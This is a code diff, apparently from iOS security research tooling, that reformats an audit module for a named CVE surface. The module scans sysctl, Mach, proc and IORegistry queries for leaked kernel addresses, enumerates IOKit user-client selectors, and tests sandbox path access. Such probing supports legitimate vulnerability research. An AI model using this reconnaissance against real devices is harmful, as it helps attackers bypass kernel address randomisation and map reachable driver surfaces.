@@ -412,9 +412,6 @@ static NSString *cstr_to_nsstring(const char *s) {
 
 /* =========================================================================
  * SIFIRLAMA / MASKELEME & BILGI SORGUSU TARAYICISI (CVE-2026-132416 Yuzeyi)
- * - sysctl MIB / isim tabanli sorgular + trailing zero-fill / sentinel / KVA kontrolu
- * - Mach task_info / host_info / mach_port_space_info / vm_region / proc_pidinfo
- * - IORegistry NSData / NSNumber / NSString maskeleme ve sentinel analizi
  * ========================================================================= */
 #if OBSERVER_INFO_QUERY_AUDIT_ENABLED
 
@@ -587,84 +584,33 @@ static NSDictionary *probe_single_sysctl_name(NSString *name) {
 }
 
 static NSArray<NSDictionary *> *scan_all_sysctl_info_queries(void) {
-    /*
-     * 1) Static baseline sysctl isimleri (kern, vm, hw, net, security, machdep, debug)
-     * 2) sysctl.name2oid + sysctl.next OID agaci yuruyusu (tum erisilebilir MIB dugumleri)
-     */
     NSMutableOrderedSet<NSString *> *namesToProbe = [NSMutableOrderedSet orderedSetWithArray:@[
-        @"kern.ostype",
-        @"kern.osrelease",
-        @"kern.osrevision",
-        @"kern.version",
-        @"kern.osversion",
-        @"kern.uuid",
-        @"kern.boottime",
-        @"kern.clockrate",
-        @"kern.hostname",
-        @"kern.bootargs",
-        @"kern.bootsessionuuid",
-        @"kern.osproductversion",
-        @"kern.osbuild",
-        @"kern.proc.all",
-        @"kern.proc.pid",
-        @"kern.procargs",
-        @"kern.procargs2",
-        @"kern.ipc.maxsockbuf",
-        @"kern.ipc.mbstat",
-        @"kern.ipc.nmbclusters",
-        @"kern.msgbuf",
-        @"kern.kdebug.enable",
-        @"kern.development",
-        @"kern.secure_kernel",
-        @"kern.hv_support",
-        @"vm.loadavg",
-        @"vm.swapusage",
-        @"vm.pagesize",
-        @"vm.vm_page_free_target",
-        @"vm.compressor_mode",
-        @"vm.cs_force_kill",
-        @"vm.cs_force_hard",
-        @"vm.cs_enforcement_panic",
-        @"hw.machine",
-        @"hw.model",
-        @"hw.ncpu",
-        @"hw.activecpu",
-        @"hw.physicalcpu",
-        @"hw.logicalcpu",
-        @"hw.memsize",
-        @"hw.usermem",
-        @"hw.pagesize",
-        @"hw.cpufamily",
-        @"hw.cpusubtype",
-        @"hw.target",
-        @"hw.product",
-        @"net.inet.tcp.pcblist",
-        @"net.inet.tcp.pcblist_n",
-        @"net.inet.tcp.pcblist64",
-        @"net.inet.udp.pcblist",
-        @"net.inet.udp.pcblist_n",
-        @"net.inet.udp.pcblist64",
-        @"net.inet.ip.pcblist",
-        @"net.inet.raw.pcblist",
-        @"net.inet.raw.pcblist_n",
-        @"net.inet6.ip6.stats",
-        @"net.local.stream.pcblist",
-        @"net.local.stream.pcblist_n",
-        @"net.local.dgram.pcblist",
-        @"net.local.dgram.pcblist_n",
-        @"net.routetable",
-        @"security.mac.sandbox.sentinel",
-        @"security.mac.amfi.force_policy",
-        @"machdep.cpu.brand_string",
-        @"machdep.ptrauth_enabled",
-        @"debug.bpf_bufsize"
+        @"kern.ostype", @"kern.osrelease", @"kern.osrevision", @"kern.version",
+        @"kern.osversion", @"kern.uuid", @"kern.boottime", @"kern.clockrate",
+        @"kern.hostname", @"kern.bootargs", @"kern.bootsessionuuid",
+        @"kern.osproductversion", @"kern.osbuild", @"kern.proc.all", @"kern.proc.pid",
+        @"kern.procargs", @"kern.procargs2", @"kern.ipc.maxsockbuf", @"kern.ipc.mbstat",
+        @"kern.ipc.nmbclusters", @"kern.msgbuf", @"kern.kdebug.enable",
+        @"kern.development", @"kern.secure_kernel", @"kern.hv_support",
+        @"vm.loadavg", @"vm.swapusage", @"vm.pagesize", @"vm.vm_page_free_target",
+        @"vm.compressor_mode", @"vm.cs_force_kill", @"vm.cs_force_hard",
+        @"vm.cs_enforcement_panic", @"hw.machine", @"hw.model", @"hw.ncpu",
+        @"hw.activecpu", @"hw.physicalcpu", @"hw.logicalcpu", @"hw.memsize",
+        @"hw.usermem", @"hw.pagesize", @"hw.cpufamily", @"hw.cpusubtype",
+        @"hw.target", @"hw.product", @"net.inet.tcp.pcblist", @"net.inet.tcp.pcblist_n",
+        @"net.inet.tcp.pcblist64", @"net.inet.udp.pcblist", @"net.inet.udp.pcblist_n",
+        @"net.inet.udp.pcblist64", @"net.inet.ip.pcblist", @"net.inet.raw.pcblist",
+        @"net.inet.raw.pcblist_n", @"net.inet6.ip6.stats", @"net.local.stream.pcblist",
+        @"net.local.stream.pcblist_n", @"net.local.dgram.pcblist",
+        @"net.local.dgram.pcblist_n", @"net.routetable",
+        @"security.mac.sandbox.sentinel", @"security.mac.amfi.force_policy",
+        @"machdep.cpu.brand_string", @"machdep.ptrauth_enabled", @"debug.bpf_bufsize"
     ]];
 
-    /* sysctl.next (CTL_SYSCTL=0, OID_NEXT=2) ile dinamik OID kesfi */
     int mibNext[CTL_MAXNAME + 2];
-    mibNext[0] = 0; /* CTL_SYSCTL */
-    mibNext[1] = 2; /* next */
-    mibNext[2] = 1; /* CTL_KERN ile basla */
+    mibNext[0] = 0;
+    mibNext[1] = 2;
+    mibNext[2] = 1;
     size_t mibLen = 3;
 
     uint32_t walked = 0;
@@ -673,13 +619,10 @@ static NSArray<NSDictionary *> *scan_all_sysctl_info_queries(void) {
     while (walked < maxWalkNodes) {
         int nextOid[CTL_MAXNAME];
         size_t nextOidLen = sizeof(nextOid);
-        if (sysctl(mibNext, (u_int)mibLen, nextOid, &nextOidLen, NULL, 0) != 0) {
-            break;
-        }
+        if (sysctl(mibNext, (u_int)mibLen, nextOid, &nextOidLen, NULL, 0) != 0) break;
         size_t nextCount = nextOidLen / sizeof(int);
         if (nextCount == 0 || nextCount > CTL_MAXNAME) break;
 
-        /* OID -> isim cevirisi (CTL_SYSCTL=0, OID_NAME=1) */
         int mibName[CTL_MAXNAME + 2];
         mibName[0] = 0;
         mibName[1] = 1;
@@ -689,9 +632,7 @@ static NSArray<NSDictionary *> *scan_all_sysctl_info_queries(void) {
         size_t nameBufLen = sizeof(nameBuf);
         if (sysctl(mibName, (u_int)(nextCount + 2), nameBuf, &nameBufLen, NULL, 0) == 0 && nameBuf[0] != '\0') {
             NSString *discovered = [NSString stringWithUTF8String:nameBuf];
-            if (discovered.length > 0) {
-                [namesToProbe addObject:discovered];
-            }
+            if (discovered.length > 0) [namesToProbe addObject:discovered];
         }
 
         memcpy(&mibNext[2], nextOid, nextCount * sizeof(int));
@@ -712,7 +653,6 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
     host_t selfHost = mach_host_self();
     pid_t selfPid = getpid();
 
-    /* 1. task_info flavor taramasi (1..40) */
     for (task_flavor_t flavor = 1; flavor <= 40; flavor++) {
         uint8_t rawBuf[512];
         memset(rawBuf, kCanaryByte, sizeof(rawBuf));
@@ -723,8 +663,7 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
 
         if (kr == KERN_SUCCESS || st.firstKvaCand != 0) {
             [out addObject:@{
-                @"api": @"task_info",
-                @"flavor": @(flavor),
+                @"api": @"task_info", @"flavor": @(flavor),
                 @"kr": [NSString stringWithFormat:@"0x%x", kr],
                 @"bytes": @((unsigned long)retBytes),
                 @"sanitization": cstr_to_nsstring(st.sanitizationClass),
@@ -736,7 +675,6 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
         }
     }
 
-    /* 2. host_info flavor taramasi (1..24) */
     for (host_flavor_t flavor = 1; flavor <= 24; flavor++) {
         uint8_t rawBuf[256];
         memset(rawBuf, kCanaryByte, sizeof(rawBuf));
@@ -747,8 +685,7 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
 
         if (kr == KERN_SUCCESS || st.firstKvaCand != 0) {
             [out addObject:@{
-                @"api": @"host_info",
-                @"flavor": @(flavor),
+                @"api": @"host_info", @"flavor": @(flavor),
                 @"kr": [NSString stringWithFormat:@"0x%x", kr],
                 @"bytes": @((unsigned long)retBytes),
                 @"sanitization": cstr_to_nsstring(st.sanitizationClass),
@@ -760,7 +697,6 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
         }
     }
 
-    /* 3. mach_port_space_info (iin_object anahtarli sifreleme / sifirlama kontrolu) */
     {
         ipc_info_space_t spaceInfo;
         ipc_info_name_array_t tableInfo = NULL;
@@ -770,8 +706,7 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
         memset(&spaceInfo, kCanaryByte, sizeof(spaceInfo));
 
         kern_return_t kr = mach_port_space_info(selfTask, &spaceInfo, &tableInfo, &tableCnt, &treeInfo, &treeCnt);
-        uint64_t firstObj = 0;
-        uint64_t kvaCand = 0;
+        uint64_t firstObj = 0, kvaCand = 0;
         uint32_t zeroObjs = 0;
         if (kr == KERN_SUCCESS && tableInfo != NULL && tableCnt > 0) {
             for (mach_msg_type_number_t i = 0; i < tableCnt; i++) {
@@ -788,8 +723,7 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
         }
 
         [out addObject:@{
-            @"api": @"mach_port_space_info",
-            @"flavor": @(tableCnt),
+            @"api": @"mach_port_space_info", @"flavor": @(tableCnt),
             @"kr": [NSString stringWithFormat:@"0x%x", kr],
             @"bytes": @((unsigned long)(tableCnt * sizeof(ipc_info_name_t))),
             @"sanitization": (kvaCand != 0) ? @"POTENTIAL_KVA_CANDIDATE"
@@ -802,13 +736,9 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
         }];
     }
 
-    /* 4. proc_pidinfo flavor taramasi (PROC_PIDTASKALLINFO vb.) */
     int procFlavors[] = {
-        PROC_PIDTASKALLINFO,
-        PROC_PIDTBSDINFO,
-        PROC_PIDTASKINFO,
-        PROC_PIDVNODEPATHINFO,
-        PROC_PIDTHREADPATHINFO
+        PROC_PIDTASKALLINFO, PROC_PIDTBSDINFO, PROC_PIDTASKINFO,
+        PROC_PIDVNODEPATHINFO, PROC_PIDTHREADPATHINFO
     };
     for (size_t i = 0; i < sizeof(procFlavors) / sizeof(procFlavors[0]); i++) {
         int fl = procFlavors[i];
@@ -819,8 +749,7 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
         buffer_sanitization_stats_t st = analyze_buffer_sanitization(rawBuf, sizeof(rawBuf), retBytes);
 
         [out addObject:@{
-            @"api": @"proc_pidinfo",
-            @"flavor": @(fl),
+            @"api": @"proc_pidinfo", @"flavor": @(fl),
             @"kr": (ret > 0) ? @"0x0" : [NSString stringWithFormat:@"errno:%d", errno],
             @"bytes": @((unsigned long)retBytes),
             @"sanitization": cstr_to_nsstring(st.sanitizationClass),
@@ -831,7 +760,6 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
         }];
     }
 
-    /* 5. vm_region_64 (VM_REGION_BASIC_INFO_64 & VM_REGION_EXTENDED_INFO) */
     {
         mach_vm_address_t addr = 0;
         mach_vm_size_t sz = 0;
@@ -847,8 +775,7 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
         buffer_sanitization_stats_t st = analyze_buffer_sanitization((const uint8_t *)&extInfo, sizeof(extInfo), retBytes);
 
         [out addObject:@{
-            @"api": @"vm_region_extended_info",
-            @"flavor": @(VM_REGION_EXTENDED_INFO),
+            @"api": @"vm_region_extended_info", @"flavor": @(VM_REGION_EXTENDED_INFO),
             @"kr": [NSString stringWithFormat:@"0x%x", kr],
             @"bytes": @((unsigned long)retBytes),
             @"sanitization": cstr_to_nsstring(st.sanitizationClass),
@@ -859,9 +786,7 @@ static NSArray<NSDictionary *> *scan_mach_and_proc_info_queries(void) {
         }];
     }
 
-    if (selfHost != MACH_PORT_NULL) {
-        mach_port_deallocate(selfTask, selfHost);
-    }
+    if (selfHost != MACH_PORT_NULL) mach_port_deallocate(selfTask, selfHost);
     return out;
 }
 
@@ -876,9 +801,7 @@ static void inspect_cf_value_for_masking(id val,
         buffer_sanitization_stats_t st = analyze_buffer_sanitization((const uint8_t *)d.bytes, d.length, d.length);
         if (st.firstKvaCand != 0 || st.sentinelMasked || st.allZero) {
             [findings addObject:@{
-                @"key": keyPath ?: @"<data>",
-                @"type": @"NSData",
-                @"len": @(d.length),
+                @"key": keyPath ?: @"<data>", @"type": @"NSData", @"len": @(d.length),
                 @"sanitization": cstr_to_nsstring(st.sanitizationClass),
                 @"kva_cand": [NSString stringWithFormat:@"0x%llx", (unsigned long long)st.firstKvaCand],
                 @"max_word": [NSString stringWithFormat:@"0x%llx", (unsigned long long)st.maxWord]
@@ -887,14 +810,11 @@ static void inspect_cf_value_for_masking(id val,
     } else if ([val isKindOfClass:[NSNumber class]]) {
         uint64_t u = [(NSNumber *)val unsignedLongLongValue];
         uint64_t kva = extract_kva_candidate(u);
-        bool sentinel = (u == 0xFFFFFFFFFFFFFFFFULL ||
-                         u == 0xDEADBEEFULL ||
+        bool sentinel = (u == 0xFFFFFFFFFFFFFFFFULL || u == 0xDEADBEEFULL ||
                          (u & 0xFFFFFFFF00000000ULL) == 0xFEEDFACE00000000ULL);
         if (kva != 0 || sentinel) {
             [findings addObject:@{
-                @"key": keyPath ?: @"<num>",
-                @"type": @"NSNumber",
-                @"len": @8,
+                @"key": keyPath ?: @"<num>", @"type": @"NSNumber", @"len": @8,
                 @"sanitization": kva != 0 ? @"POTENTIAL_KVA_CANDIDATE" : @"SENTINEL_OR_ADDRPERM_MASKED",
                 @"kva_cand": [NSString stringWithFormat:@"0x%llx", (unsigned long long)kva],
                 @"max_word": [NSString stringWithFormat:@"0x%llx", (unsigned long long)u]
@@ -903,36 +823,23 @@ static void inspect_cf_value_for_masking(id val,
     } else if ([val isKindOfClass:[NSDictionary class]]) {
         NSDictionary *dict = (NSDictionary *)val;
         for (id k in dict) {
-            NSString *childKey = [NSString stringWithFormat:@"%@.%@", keyPath ?: @"", k];
-            inspect_cf_value_for_masking(dict[k], childKey, findings, depth + 1);
+            inspect_cf_value_for_masking(dict[k], [NSString stringWithFormat:@"%@.%@", keyPath ?: @"", k], findings, depth + 1);
         }
     } else if ([val isKindOfClass:[NSArray class]]) {
         NSArray *arr = (NSArray *)val;
         NSUInteger lim = MIN((NSUInteger)16, arr.count);
         for (NSUInteger i = 0; i < lim; i++) {
-            NSString *childKey = [NSString stringWithFormat:@"%@[%lu]", keyPath ?: @"", (unsigned long)i];
-            inspect_cf_value_for_masking(arr[i], childKey, findings, depth + 1);
+            inspect_cf_value_for_masking(arr[i], [NSString stringWithFormat:@"%@[%lu]", keyPath ?: @"", (unsigned long)i], findings, depth + 1);
         }
     }
 }
 
 static NSArray<NSDictionary *> *scan_ioregistry_masking_and_zeroing(void) {
     NSArray<NSString *> *regServices = @[
-        @"IOPlatformExpertDevice",
-        @"AppleARMIODevice",
-        @"AppleGen3DART",
-        @"AppleT8110DART",
-        @"IOSurfaceRoot",
-        @"AGXAcceleratorG14",
-        @"AGXAcceleratorG14P",
-        @"AGXAcceleratorG15",
-        @"AGXAccelerator",
-        @"IOMobileFramebuffer",
-        @"AppleAVE2Driver",
-        @"AppleSEPManager",
-        @"AppleSPU",
-        @"IOHIDSystem",
-        @"AppleUSBHostController"
+        @"IOPlatformExpertDevice", @"AppleARMIODevice", @"AppleGen3DART", @"AppleT8110DART",
+        @"IOSurfaceRoot", @"AGXAcceleratorG14", @"AGXAcceleratorG14P", @"AGXAcceleratorG15",
+        @"AGXAccelerator", @"IOMobileFramebuffer", @"AppleAVE2Driver", @"AppleSEPManager",
+        @"AppleSPU", @"IOHIDSystem", @"AppleUSBHostController"
     ];
 
     NSMutableArray<NSDictionary *> *findings = [NSMutableArray array];
@@ -980,16 +887,11 @@ static void run_info_query_and_masking_audit(NSMutableDictionary *reportObj, NSM
 
     reportObj[@"info_query_audit"] = @{
         @"summary": @{
-            @"sysctl_total": @(sysctlRes.count),
-            @"sysctl_read_ok": @(sysctlOk),
-            @"sysctl_gated_or_hidden": @(sysctlGated),
-            @"sysctl_bzero": @(sysctlZeroed),
-            @"sysctl_masked": @(sysctlMasked),
-            @"sysctl_kva_cand": @(sysctlKva),
-            @"mach_proc_total": @(machRes.count),
-            @"mach_bzero": @(machZeroed),
-            @"mach_masked_or_keyed": @(machMasked),
-            @"mach_kva_cand": @(machKva),
+            @"sysctl_total": @(sysctlRes.count), @"sysctl_read_ok": @(sysctlOk),
+            @"sysctl_gated_or_hidden": @(sysctlGated), @"sysctl_bzero": @(sysctlZeroed),
+            @"sysctl_masked": @(sysctlMasked), @"sysctl_kva_cand": @(sysctlKva),
+            @"mach_proc_total": @(machRes.count), @"mach_bzero": @(machZeroed),
+            @"mach_masked_or_keyed": @(machMasked), @"mach_kva_cand": @(machKva),
             @"ioreg_masking_hits": @(ioregRes.count)
         },
         @"sysctl": sysctlRes,
@@ -997,25 +899,16 @@ static void run_info_query_and_masking_audit(NSMutableDictionary *reportObj, NSM
         @"ioregistry_masking": ioregRes
     };
 
-    [md appendString:@"
-## Info Queries & Zeroing/Masking Audit (CVE-2026-132416 Surface)
-
-"];
-    [md appendFormat:@"- **sysctl**: total=%lu read_ok=%lu gated/hidden=%lu bzero=%lu masked=%lu kva_cand=%lu
-",
+    [md appendString:@"\n## Info Queries & Zeroing/Masking Audit (CVE-2026-132416 Surface)\n\n"];
+    [md appendFormat:@"- **sysctl**: total=%lu read_ok=%lu gated/hidden=%lu bzero=%lu masked=%lu kva_cand=%lu\n",
      (unsigned long)sysctlRes.count, (unsigned long)sysctlOk, (unsigned long)sysctlGated,
      (unsigned long)sysctlZeroed, (unsigned long)sysctlMasked, (unsigned long)sysctlKva];
-    [md appendFormat:@"- **Mach/Task/Host/Proc**: total=%lu bzero=%lu masked/keyed=%lu kva_cand=%lu
-",
+    [md appendFormat:@"- **Mach/Task/Host/Proc**: total=%lu bzero=%lu masked/keyed=%lu kva_cand=%lu\n",
      (unsigned long)machRes.count, (unsigned long)machZeroed, (unsigned long)machMasked, (unsigned long)machKva];
-    [md appendFormat:@"- **IORegistry Zero/Mask/KVA Hits**: %lu
+    [md appendFormat:@"- **IORegistry Zero/Mask/KVA Hits**: %lu\n\n", (unsigned long)ioregRes.count];
 
-", (unsigned long)ioregRes.count];
-
-    [md appendString:@"| Source / Query | Status / Flavor | Sanitization Class | Bytes / TailZero | KVA Cand |
-"];
-    [md appendString:@"| --- | --- | --- | --- | --- |
-"];
+    [md appendString:@"| Source / Query | Status / Flavor | Sanitization Class | Bytes / TailZero | KVA Cand |\n"];
+    [md appendString:@"| --- | --- | --- | --- | --- |\n"];
 
     for (NSDictionary *item in sysctlRes) {
         NSString *san = item[@"sanitization"] ?: @"";
@@ -1024,8 +917,7 @@ static void run_info_query_and_masking_audit(NSMutableDictionary *reportObj, NSM
             [san isEqualToString:@"SENTINEL_OR_ADDRPERM_MASKED"] ||
             [san hasPrefix:@"BZERO"] ||
             [st isEqualToString:@"SANDBOX_OR_PERM_GATED"]) {
-            [md appendFormat:@"| sysctl:`%@` | %@ (err=%@) | %@ | %@ / tail=%@ | `%@` |
-",
+            [md appendFormat:@"| sysctl:`%@` | %@ (err=%@) | %@ | %@ / tail=%@ | `%@` |\n",
              item[@"name"], st, item[@"errno"],
              san.length ? san : @"-",
              item[@"out_len"] ?: @0,
@@ -1035,15 +927,13 @@ static void run_info_query_and_masking_audit(NSMutableDictionary *reportObj, NSM
     }
 
     for (NSDictionary *item in machRes) {
-        [md appendFormat:@"| `%@` | flavor=%@ (%@) | %@ | %@ / tail=%@ | `%@` |
-",
+        [md appendFormat:@"| `%@` | flavor=%@ (%@) | %@ | %@ / tail=%@ | `%@` |\n",
          item[@"api"], item[@"flavor"], item[@"kr"],
          item[@"sanitization"], item[@"bytes"], item[@"zeroed_tail"], item[@"kva_cand"]];
     }
 
     for (NSDictionary *item in ioregRes) {
-        [md appendFormat:@"| ioreg:`%@` | %@ | %@ | len=%@ | `%@` |
-",
+        [md appendFormat:@"| ioreg:`%@` | %@ | %@ | len=%@ | `%@` |\n",
          item[@"key"], item[@"type"], item[@"sanitization"], item[@"len"], item[@"kva_cand"]];
     }
 
@@ -1073,20 +963,15 @@ static void collect_neighbor_classes(io_service_t svc, const io_name_t plane,
     while ((entry = IOIteratorNext(iter)) != 0 && outNames.count < limit) {
         io_name_t cls = {0};
         IOObjectGetClass(entry, cls);
-        NSString *label = [NSString stringWithFormat:@"%@:%s",
-                           parents ? @"P" : @"C", cls];
-        if (![outNames containsObject:label]) {
-            [outNames addObject:label];
-        }
+        NSString *label = [NSString stringWithFormat:@"%@:%s", parents ? @"P" : @"C", cls];
+        if (![outNames containsObject:label]) [outNames addObject:label];
         IOObjectRelease(entry);
     }
     IOObjectRelease(iter);
 }
 
 static NSDictionary *probe_selector_shape_summary(io_connect_t conn) {
-    uint32_t acceptedSels = 0;
-    uint32_t badArgSels = 0;
-    uint32_t gatedSels = 0;
+    uint32_t acceptedSels = 0, badArgSels = 0, gatedSels = 0;
     NSMutableArray *hits = [NSMutableArray array];
 
     for (uint32_t sel = 0; sel <= 16; sel++) {
@@ -1130,11 +1015,7 @@ static NSDictionary *probe_selector_window_readonly(io_connect_t conn, uint32_t 
         if (kr == KERN_SUCCESS) {
             okCnt++;
             if (activeSels.count < 12) {
-                [activeSels addObject:@{
-                    @"selector": @(sel),
-                    @"inputSize": @0,
-                    @"outputSize": @((unsigned long)stSz)
-                }];
+                [activeSels addObject:@{ @"selector": @(sel), @"inputSize": @0, @"outputSize": @((unsigned long)stSz) }];
             }
         } else if (kr == (kern_return_t)0xe00002c2) {
             badArgCnt++;
@@ -1148,10 +1029,8 @@ static NSDictionary *probe_selector_window_readonly(io_connect_t conn, uint32_t 
     }
 
     return @{
-        @"ok": @(okCnt),
-        @"bad_arg": @(badArgCnt),
-        @"gated": @(gateCnt),
-        @"other": @(otherCnt),
+        @"ok": @(okCnt), @"bad_arg": @(badArgCnt),
+        @"gated": @(gateCnt), @"other": @(otherCnt),
         @"active_sample": activeSels
     };
 }
@@ -1164,11 +1043,7 @@ static NSDictionary *inspect_registry_keys_summary(io_service_t svc) {
     NSDictionary *dict = (__bridge_transfer NSDictionary *)props;
     NSArray *allKeys = dict.allKeys ?: @[];
     NSUInteger limit = MIN((NSUInteger)8, allKeys.count);
-    NSArray *sample = [allKeys subarrayWithRange:NSMakeRange(0, limit)];
-    return @{
-        @"key_count": @(allKeys.count),
-        @"sample_keys": sample
-    };
+    return @{ @"key_count": @(allKeys.count), @"sample_keys": [allKeys subarrayWithRange:NSMakeRange(0, limit)] };
 }
 
 static void run_focused_selector_and_registry_diff(NSMutableDictionary *reportObj, NSMutableString *md) {
@@ -1184,17 +1059,10 @@ static void run_focused_selector_and_registry_diff(NSMutableDictionary *reportOb
             io_connect_t conn = 0;
             kern_return_t okr = IOServiceOpen(svc, mach_task_self(), t, &conn);
             if (okr == KERN_SUCCESS && conn) {
-                [typeMaps addObject:@{
-                    @"type": @(t),
-                    @"open_kr": @"0x0",
-                    @"sel_0_64": probe_selector_window_readonly(conn, 64)
-                }];
+                [typeMaps addObject:@{ @"type": @(t), @"open_kr": @"0x0", @"sel_0_64": probe_selector_window_readonly(conn, 64) }];
                 IOServiceClose(conn);
             } else {
-                [typeMaps addObject:@{
-                    @"type": @(t),
-                    @"open_kr": [NSString stringWithFormat:@"0x%x", okr]
-                }];
+                [typeMaps addObject:@{ @"type": @(t), @"open_kr": [NSString stringWithFormat:@"0x%x", okr] }];
             }
         }
         IOObjectRelease(svc);
@@ -1206,26 +1074,18 @@ static void run_focused_selector_and_registry_diff(NSMutableDictionary *reportOb
     for (NSString *svcName in diffServices) {
         io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching(svcName.UTF8String));
         if (!svc) continue;
-        [regDiffs addObject:@{
-            @"service": svcName,
-            @"registry": inspect_registry_keys_summary(svc)
-        }];
+        [regDiffs addObject:@{ @"service": svcName, @"registry": inspect_registry_keys_summary(svc) }];
         IOObjectRelease(svc);
     }
 
     reportObj[@"focused_selector_maps"] = focusResults;
     reportObj[@"registry_gate_diffs"] = regDiffs;
 
-    [md appendString:@"
-## Focused Selector & Registry Diff
-
-"];
+    [md appendString:@"\n## Focused Selector & Registry Diff\n\n"];
     for (NSDictionary *entry in regDiffs) {
         NSDictionary *reg = entry[@"registry"];
-        [md appendFormat:@"- **%@**: keys=%@ sample=%@
-",
-         entry[@"service"], reg[@"key_count"],
-         [(NSArray *)reg[@"sample_keys"] componentsJoinedByString:@", "]];
+        [md appendFormat:@"- **%@**: keys=%@ sample=%@\n",
+         entry[@"service"], reg[@"key_count"], [(NSArray *)reg[@"sample_keys"] componentsJoinedByString:@", "]];
     }
     for (NSDictionary *svcMap in focusResults) {
         for (NSDictionary *tm in svcMap[@"types"] ?: @[]) {
@@ -1236,18 +1096,12 @@ static void run_focused_selector_and_registry_diff(NSMutableDictionary *reportOb
             NSMutableArray<NSString *> *sampleParts = [NSMutableArray array];
             for (NSDictionary *item in samples) {
                 [sampleParts addObject:[NSString stringWithFormat:@"sel=%@(%@/%@)",
-                                        item[@"selector"],
-                                        item[@"inputSize"],
-                                        item[@"outputSize"]]];
+                                        item[@"selector"], item[@"inputSize"], item[@"outputSize"]]];
             }
-            NSString *sampleStr = sampleParts.count > 0
-                ? [sampleParts componentsJoinedByString:@", "]
-                : @"-";
+            NSString *sampleStr = sampleParts.count > 0 ? [sampleParts componentsJoinedByString:@", "] : @"-";
 
-            [md appendFormat:@"- **%@** (t=%@): ok=%@ bad_arg=%@ gated=%@ other=%@ active=[%@]
-",
-             svcMap[@"service"], tm[@"type"],
-             sw[@"ok"], sw[@"bad_arg"], sw[@"gated"], sw[@"other"], sampleStr];
+            [md appendFormat:@"- **%@** (t=%@): ok=%@ bad_arg=%@ gated=%@ other=%@ active=[%@]\n",
+             svcMap[@"service"], tm[@"type"], sw[@"ok"], sw[@"bad_arg"], sw[@"gated"], sw[@"other"], sampleStr];
         }
     }
 
@@ -1260,9 +1114,7 @@ static bool is_zero_kr_string(NSString *krStr) {
     if (![krStr isKindOfClass:[NSString class]]) return false;
     unsigned long long parsed = 0;
     NSScanner *scanner = [NSScanner scannerWithString:krStr];
-    if ([scanner scanHexLongLong:&parsed] && scanner.isAtEnd) {
-        return (parsed == 0ULL);
-    }
+    if ([scanner scanHexLongLong:&parsed] && scanner.isAtEnd) return (parsed == 0ULL);
     return [krStr isEqualToString:@"0x0"];
 }
 
@@ -1276,17 +1128,12 @@ static void run_injected_surface_audit_and_report(void) {
     ];
 
     NSMutableArray *serviceEntries = [NSMutableArray array];
-
     for (NSString *name in targets) {
         io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching(name.UTF8String));
         if (!svc) {
             [serviceEntries addObject:@{
-                @"service": name,
-                @"present": @NO,
-                @"status": @"UNMAPPED_OR_ABSENT",
-                @"prop_keys": @0,
-                @"neighbors": @[],
-                @"open_types": @[]
+                @"service": name, @"present": @NO, @"status": @"UNMAPPED_OR_ABSENT",
+                @"prop_keys": @0, @"neighbors": @[], @"open_types": @[]
             }];
             continue;
         }
@@ -1304,7 +1151,6 @@ static void run_injected_surface_audit_and_report(void) {
 
         NSMutableArray *openTypes = [NSMutableArray array];
         NSString *bestStatus = @"PRESENT_NO_OPEN";
-
         for (uint32_t t = 0; t <= 4; t++) {
             io_connect_t c = 0;
             kern_return_t okr = IOServiceOpen(svc, mach_task_self(), t, &c);
@@ -1317,33 +1163,20 @@ static void run_injected_surface_audit_and_report(void) {
             } else if (okr == (kern_return_t)0xe00002bc && ![bestStatus isEqualToString:@"CONFIRMED_OPEN"]) {
                 bestStatus = @"ENTITLEMENT_GATED";
             }
-            [openTypes addObject:@{
-                @"type": @(t),
-                @"kr": [NSString stringWithFormat:@"0x%x", okr],
-                @"status": stStr,
-                @"shape": shapeInfo
-            }];
+            [openTypes addObject:@{ @"type": @(t), @"kr": [NSString stringWithFormat:@"0x%x", okr], @"status": stStr, @"shape": shapeInfo }];
         }
-
         IOObjectRelease(svc);
 
         [serviceEntries addObject:@{
-            @"service": name,
-            @"present": @YES,
-            @"status": bestStatus,
-            @"prop_keys": @(propKeys),
-            @"neighbors": neighbors,
-            @"open_types": openTypes
+            @"service": name, @"present": @YES, @"status": bestStatus,
+            @"prop_keys": @(propKeys), @"neighbors": neighbors, @"open_types": openTypes
         }];
     }
 
     NSArray<NSString *> *envPaths = @[
-        @"/var/mobile/Containers/Data/Application",
-        @"/var/mobile/Library/Caches",
-        @"/var/containers/Shared/SystemGroup",
-        @"/private/preboot",
-        @"/System/Library/Extensions",
-        @"/System/Library/Frameworks/IOSurface.framework",
+        @"/var/mobile/Containers/Data/Application", @"/var/mobile/Library/Caches",
+        @"/var/containers/Shared/SystemGroup", @"/private/preboot",
+        @"/System/Library/Extensions", @"/System/Library/Frameworks/IOSurface.framework",
         @"/System/Library/Frameworks/Metal.framework"
     ];
 
@@ -1352,21 +1185,13 @@ static void run_injected_surface_audit_and_report(void) {
         const char *cp = p.UTF8String;
         struct stat stBuf;
         memset(&stBuf, 0, sizeof(stBuf));
-        int rOk = access(cp, R_OK);
-        int rErr = (rOk != 0) ? errno : 0;
-        int wOk = access(cp, W_OK);
-        int wErr = (wOk != 0) ? errno : 0;
-        int sOk = stat(cp, &stBuf);
-        int sErr = (sOk != 0) ? errno : 0;
-
+        int rOk = access(cp, R_OK), rErr = (rOk != 0) ? errno : 0;
+        int wOk = access(cp, W_OK), wErr = (wOk != 0) ? errno : 0;
+        int sOk = stat(cp, &stBuf), sErr = (sOk != 0) ? errno : 0;
         [pathEntries addObject:@{
-            @"path": p,
-            @"r_ok": @(rOk == 0),
-            @"r_errno": @(rErr),
-            @"w_ok": @(wOk == 0),
-            @"w_errno": @(wErr),
-            @"stat_ok": @(sOk == 0),
-            @"stat_errno": @(sErr),
